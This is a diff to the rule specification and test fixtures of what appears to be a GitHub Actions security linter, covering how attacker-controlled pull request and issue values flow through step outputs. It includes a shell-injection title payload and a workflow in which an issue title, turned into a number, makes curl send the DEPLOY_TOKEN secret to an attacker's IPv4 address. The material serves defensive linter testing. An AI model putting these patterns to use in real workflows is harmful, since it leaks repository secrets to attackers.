@@ -96,11 +96,11 @@
 - label-base-branch: a job on pull_request_target with the activity type labeled, where the run of the job starts when a workflow of the repository of the job adds a label to the pull request of an attacker by running actions/labeler with a token other than the GITHUB_TOKEN (a label that a step adds with a token other than the GITHUB_TOKEN starts a run with the activity type labeled), where actions/labeler adds the label only when the name of the base branch of the pull request matches the configuration of actions/labeler: the attacker chooses the base branch among the branches of the repository, and the linter does not know the branches of the repository
 - label-set: a job on pull_request_target with the activity type labeled, where the run of the job starts when a workflow of the repository of the job adds a label to the pull request of an attacker by running actions/labeler with a token other than the GITHUB_TOKEN (a label that a step adds with a token other than the GITHUB_TOKEN starts a run with the activity type labeled), where the if of the job requires both the label that starts the run and another label, and one run of actions/labeler adds both labels: GitHub's documents do not say, and the authors of the rule did not observe, whether the labels of the pull request in the payload of the labeled run include the other label
 - labeler-unknown: a job on pull_request_target with the activity type labeled, where the run of the job starts when a workflow of the repository of the job adds a label to the pull request of an attacker by running actions/labeler with a token other than the GITHUB_TOKEN (a label that a step adds with a token other than the GITHUB_TOKEN starts a run with the activity type labeled), where the linter does not know at least one of the following: the release of actions/labeler; the path or the syntax of the configuration of actions/labeler; the pull request that actions/labeler labels; the source of the token of actions/labeler; whether a step of actions/checkout before the step of actions/labeler checks out the code of the pull request of the attacker; whether the step of actions/checkout runs; whether the step of actions/checkout fails and stops the job; when the if of the step of actions/labeler is true only when a step that runs before the step of actions/labeler, in the job that runs actions/labeler, has failed or the run of the workflow that runs actions/labeler is cancelled (for example, if: failure()), in a job where a step before the step of actions/labeler whose continue-on-error is not the literal true, the container or a service of the job, or the pre step of an action of any step of the job (before or after the step of actions/labeler) can fail the job, whether the attacker can make a step that runs before the step of actions/labeler fail, or can make the run of the workflow that runs actions/labeler cancelled; when the if of the job that runs actions/labeler, or the if of a job that the job that runs actions/labeler depends on through the needs key (directly or through other jobs), is true only when a job that the job with the if depends on through the needs key has not succeeded or the run of the workflow that runs actions/labeler is cancelled (for example, if: failure()), whether the attacker can make a job that the job with the if depends on through the needs key fail, be skipped, or be cancelled, or can make the run of the workflow that runs actions/labeler cancelled; or, when the step of actions/labeler has an if that runs the step of actions/labeler only in a cancelled run, such as cancelled(), whether the attacker can make the run of the workflow that runs actions/labeler cancelled
-- step-output-run: the output of a step that runs a script (steps.&lt;id>.outputs), which the script writes to \$GITHUB_OUTPUT, unless the script writes the output only as literal text, shell variables to which the script assigns only literal text (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and \${{ }} of which no reference is one that an attacker controls or one that is inconclusive
+- step-output-run: the output of a step that runs a script (steps.&lt;id>.outputs), which the script writes to \$GITHUB_OUTPUT, unless the script writes the output only as literal text, numbers that the shell makes (\$?, \$#, \$(( ))), shell variables to which the script assigns only literal text and such numbers (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and \${{ }} of which no reference is one that an attacker controls or one that is inconclusive
 - step-output-local-action: the output of a step that uses a local action (./, in the workspace of the job, which is the repository that the job checks out; \$/, the repository of the action)
 - step-output-remote-action: the output of a step that uses an action of another repository
 - step-output-docker: the output of a step that runs a Docker image (docker://), which the image writes at run time
-- job-output: the output of another job of the workflow (needs.&lt;id>.outputs), unless the value of the output in jobs.&lt;id>.outputs is literal text and outputs of steps that run a script, and each of the scripts writes the output of the step only as literal text, shell variables to which the script assigns only literal text (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and \${{ }} of which no reference is one that an attacker controls or one that is inconclusive
+- job-output: the output of another job of the workflow (needs.&lt;id>.outputs), unless the value of the output in jobs.&lt;id>.outputs is literal text and outputs of steps that run a script, and each of the scripts writes the output of the step only as literal text, numbers that the shell makes (\$?, \$#, \$(( ))), shell variables to which the script assigns only literal text and such numbers (on every path to the write, by assignments that the rule follows: not in a case, nor in a script that runs eval, source or trap), and \${{ }} of which no reference is one that an attacker controls or one that is inconclusive
 - job-output-local-call: the output of a job that calls a reusable workflow of the same repository
 - job-output-remote-call: the output of a job that calls a reusable workflow of another repository
 - input-dispatch: an input of workflow_dispatch (inputs, github.event.inputs): whoever dispatches the workflow chooses the value of the input. A credential whose only write access is to the permission Actions can dispatch the workflow, and the credential premise keeps the holder of such a credential as a possible attacker; the linter does not know whether such a credential exists or who holds it. The rule reports the value in a job with an environment that has required reviewers too, where a required reviewer of the environment can stop the run. An input of the type choice whose options are each written out of ASCII letters, digits and -\_.,:/@+= alone gives no such place, and an input of the type boolean gives no such place, when workflow_call declares no input of the same name: GitHub refuses a dispatch whose value of an input of the type choice is not one of the options of the input (HTTP 422, observed on 2026-12-01 with gh workflow run and with the REST API, also for a default that is not one of the options), GitHub refuses a dispatch whose value of an input of the type boolean is not true or false (HTTP 422, observed on 2026-12-28 with the REST API, also for a default that is not true or false), and an input of either type is empty on a run of another event. GitHub does not check the value of an input of the type number (observed on 2026-12-28 with the REST API), so an input of the type number gives the place
@@ -30185,6 +30185,36 @@ Another rule declares each of these with the same text: the text is under shared
                 echo "${{ github.event['pull_request']['merge_commit_sha'] }}"
                 echo "${{ github.event['pull_request']['created_at'] }}"
       ```
+    - controlled.shell-number.yml (workflow, true-negative)
+      ```yaml
+      # situation: on pull_request_target, the step s checks the title of the
+      #   pull request with grep, keeps the exit status of grep in status, and
+      #   writes status to the output v and one more than the length of the title
+      #   to the output n; the next step writes both outputs into its run script
+      #   by ${{ }}.
+      # reason: $? and $(( )) give digits, after a sign for $(( )), whatever the
+      #   title is
+      #   (https://www.gnu.org/software/bash/manual/bash.html#Special-Parameters),
+      #   so neither output holds shell code.
+      # attack-value: github.event.pull_request.title = "\"; echo PWNED; echo \""
+      # attack-run-behavior: grep does not find the word, the outputs are v=1 and
+      #   n=22, and echo prints "1 22".
+      on: pull_request_target
+      permissions: {}
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          steps:
+            - id: s
+              env:
+                TITLE: ${{ github.event.pull_request.title }}
+              run: |
+                status=0
+                grep -q release <<< "$TITLE" || status=$?
+                echo "v=$status" >> "$GITHUB_OUTPUT"
+                echo "n=$((${#TITLE} + 1))" >> "$GITHUB_OUTPUT"
+            - run: echo "${{ steps.s.outputs.v }} ${{ steps.s.outputs.n }}"
+      ```
     - controlled.status-changed.yml (workflow, true-negative)
       ```yaml
       # situation: the job runs on issues status_changed and writes
@@ -53843,7 +53873,7 @@ Another rule declares each of these with the same text: the text is under shared
             run: |
               curl -fsS "https://${{ github.event.issue.title }}/status"
     ```
-- shell-derived: an attacker's value the script makes: an assignment, \$( ), a function's argument (\$1), standard input
+- shell-derived: an attacker's value the script makes: an assignment, \$( ), a function's argument (\$1), standard input. So is a number that a script makes by \$(( )) of an attacker's value and writes to an output, in a later step or job that puts the output at the place of the host: curl reads the number as an IPv4 address
   - finding kinds: request-forgery.action-input, request-forgery.credential-host, request-forgery.runner-network
   - disposition: todo (needs: same-file)
   - example: shell-derived.yml (workflow, undetected)
@@ -53871,6 +53901,34 @@ Another rule declares each of these with the same text: the text is under shared
           - run: |
               read -r HOST _ <<< "$TITLE"
               curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://$HOST/status"
+    ```
+  - example: shell-derived.number.yml (workflow, undetected)
+    ```yaml
+    # situation: on issues, the step s adds 0 to the issue's title by $(( )) and
+    #   writes the number to the output o, and the next step sends a request with
+    #   curl and the secret DEPLOY_TOKEN to the host steps.s.outputs.o names.
+    # reason: curl reads a host that is one number as an IPv4 address, so the
+    #   secret goes to the address the attacker writes.
+    # cause: the rule reads an output that a script writes only from numbers that
+    #   the shell makes as a value that no attacker controls.
+    # attack: the attacker opens an issue titled 3405803786, the number of
+    #   203.0.113.10, the address of a server the attacker runs.
+    # attack-run-behavior: curl sends the request with Authorization: Bearer and
+    #   the value of DEPLOY_TOKEN to 203.0.113.10, and the server of the
+    #   attacker logs the header.
+    on: issues
+    jobs:
+      j:
+        runs-on: ubuntu-latest
+        env:
+          DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+        steps:
+          - id: s
+            env:
+              TITLE: ${{ github.event.issue.title }}
+            run: echo "o=$((TITLE + 0))" >> "$GITHUB_OUTPUT"
+          - run: |
+              curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "http://${{ steps.s.outputs.o }}/status"
     ```
 - redirect: a fixed destination that redirects the request to another host, where curl sends the headers of -H but Authorization and Cookie, and wget sends its --header: the holder of the fixed destination decides the redirect
   - finding kinds: request-forgery.action-input, request-forgery.credential-host, request-forgery.runner-network
